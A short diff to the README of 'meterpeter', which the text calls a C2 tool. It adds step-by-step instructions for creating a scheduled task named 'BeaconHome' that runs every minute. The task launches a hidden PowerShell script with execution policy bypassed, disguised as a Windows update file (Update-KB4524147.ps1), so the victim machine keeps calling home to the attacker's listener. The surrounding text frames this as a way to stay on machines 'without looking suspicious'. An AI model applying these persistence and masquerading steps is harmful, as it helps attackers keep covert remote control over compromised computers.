@@ -54,6 +54,13 @@ on your machines without looking suspicious, that's the reason why we tend to co
 <br />
 
 ### meterpeter - Migrate from Client.exe to a stable connection
-`powershell.exe -exec Bypass -w 1 -File "$env:tmp\Update-KB4524147.ps1"`
+1º - **`:meterpeter:Adv:Task> create`**<= Create a new task<br />
+2º - **` - Input TaskName to create: BeaconHome`** <= TaskName to Create<br />
+3º - **` - Input Interval (in minuts): 1`** <= beacon Home with 1 minute of interval<br />
+4º - **` - Task Duration (from 1 TO 9 Hours): 1`** <= Task duration (it does not work on baterie)<br />
+5º - **` - Input Command|Binary Path: powershell.exe -exec Bypass -w 1 -File "$env:tmp\Update-KB4524147.ps1"`**<br />
+6º - **`:meterpeter> exit`** <= Exit meterpeter C2 and put it on Listenner Mode<br />
+
+
 
 ---
